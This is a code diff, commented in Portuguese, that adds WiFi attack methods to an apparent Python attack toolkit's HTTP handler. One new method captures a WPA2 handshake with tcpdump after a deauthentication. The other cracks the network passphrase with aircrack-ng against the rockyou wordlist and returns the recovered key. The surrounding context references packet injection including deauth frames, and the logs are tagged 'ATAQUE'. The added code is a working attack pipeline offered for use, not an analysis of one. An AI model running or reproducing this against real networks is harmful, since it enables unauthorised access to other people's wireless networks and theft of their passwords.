@@ -4442,6 +4442,51 @@ class Handler(BaseHTTPRequestHandler):
             self.app.log.error(f"Erro scapy: {str(e)}", extra=L("ATAQUE"))
             return False
 
+    def _capturar_handshake(self, bssid, iface_monitor, duracao=30):
+        """Captura 4-way handshake WPA2 (aguarda reconexão após deauth)"""
+        try:
+            arquivo = f"/tmp/handshake_{bssid.replace(':', '')}.cap"
+            # tcpdump filtra apenas handshake do AP específico
+            cmd = ["tcpdump", "-i", iface_monitor, "-w", arquivo,
+                   f"(ether host {bssid}) or (wlan addr1 {bssid} or wlan addr2 {bssid})"]
+
+            self.app.log.debug(f"Capturando handshake por {duracao}s", extra=L("ATAQUE"))
+            proc = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
+            time.sleep(duracao)  # Espera reconexão
+            proc.terminate()
+
+            return arquivo
+        except Exception as e:
+            self.app.log.error(f"Erro captura: {str(e)}", extra=L("ATAQUE"))
+            return None
+
+    def _quebrar_senha_wpa2(self, arquivo_cap, bssid, wordlist="/usr/share/wordlists/rockyou.txt"):
+        """Quebra senha WPA2 com aircrack-ng"""
+        try:
+            if not os.path.exists(wordlist):
+                self.app.log.warning(f"Wordlist não encontrada: {wordlist}", extra=L("ATAQUE"))
+                return None
+
+            cmd = ["aircrack-ng", "-w", wordlist, "-b", bssid, arquivo_cap]
+            self.app.log.debug(f"Quebra WPA2: {' '.join(cmd[:4])}", extra=L("ATAQUE"))
+
+            proc = subprocess.run(cmd, capture_output=True, text=True, timeout=600)  # 10 min timeout
+
+            # Procura pela senha na saída
+            if "KEY FOUND!" in proc.stdout or "Passphrase" in proc.stdout:
+                linhas = proc.stdout.split('\n')
+                for linha in linhas:
+                    if "KEY FOUND!" in linha or "Passphrase" in linha:
+                        return linha.strip()
+
+            return None
+        except subprocess.TimeoutExpired:
+            self.app.log.warning("Timeout na quebra WPA2 (10 min)", extra=L("ATAQUE"))
+            return None
+        except Exception as e:
+            self.app.log.error(f"Erro quebra WPA2: {str(e)}", extra=L("ATAQUE"))
+            return None
+
     def _post_injetar_pacote(self, d, tok):
         """Injeta pacotes WiFi (beacon, probe, deauth, etc)"""
         tipo = str(d.get("tipo") or "").strip().lower()
